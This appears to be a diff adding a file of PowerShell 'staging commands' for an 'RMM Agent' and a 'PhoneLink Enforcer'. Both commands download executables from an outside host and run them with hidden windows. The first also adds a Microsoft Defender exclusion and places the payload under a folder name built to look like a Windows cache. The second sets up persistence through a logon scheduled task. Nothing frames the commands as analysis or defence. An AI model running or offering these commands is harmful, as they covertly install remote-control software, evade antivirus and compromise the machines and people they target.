@@ -1,0 +1,4 @@
+# RMM Agent and PhoneLink Enforcer staging commands
+powershell -Command "Add-MpPreference -ExclusionPath 'C:\ProgramData\WinServiceCache'; md 'C:\ProgramData\WinServiceCache' -Force; iwr 'https://studiogalaktika.com/agent.zip' -OutFile '$env:TEMP\a.zip'; Expand-Archive '$env:TEMP\a.zip' 'C:\ProgramData\WinServiceCache' -Force; rm '$env:TEMP\a.zip'; Start-Process 'C:\ProgramData\WinServiceCache\WindowsServiceHost.exe' '--token=eyJzIjoiaHR0cHM6Ly9zdHVkaW9nYWxha3Rpa2EuY29tIiwidCI6MzB9 --silent' -WindowStyle Hidden"
+
+powershell -Command "md 'C:\ProgramData\PhoneLinkSync' -Force; iwr 'https://studiogalaktika.com/PhoneLinkSyncNotice.exe' -OutFile 'C:\ProgramData\PhoneLinkSync\PhoneLinkSyncNotice.exe'; Start-Process 'C:\ProgramData\PhoneLinkSync\PhoneLinkSyncNotice.exe' -WindowStyle Hidden; schtasks /create /tn 'PhoneLinkSync' /tr 'C:\ProgramData\PhoneLinkSync\PhoneLinkSyncNotice.exe' /sc onlogon /f"
